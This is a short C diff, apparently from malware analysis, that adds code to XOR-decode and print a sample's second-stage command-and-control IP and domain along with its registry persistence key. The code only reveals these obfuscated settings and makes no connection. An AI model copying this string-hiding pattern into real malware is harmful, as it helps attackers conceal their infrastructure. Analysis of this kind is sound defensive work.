@@ -26,3 +26,9 @@ void stage2_init(void) {
     memcpy(ip,  enc_ip,  sizeof(enc_ip));
     memcpy(dom, enc_dom, sizeof(enc_dom));
     xor_decode(ip,  sizeof(enc_ip)  - 1);
+    xor_decode(dom, sizeof(enc_dom) - 1);
+    printf("[*] Stage2 C2 : %s / %s\n", (char*)ip, (char*)dom);
+    printf("[*] Persist   : %s\n", REG_KEY);
+}
+
+int main(void) { stage2_init(); return 0; }
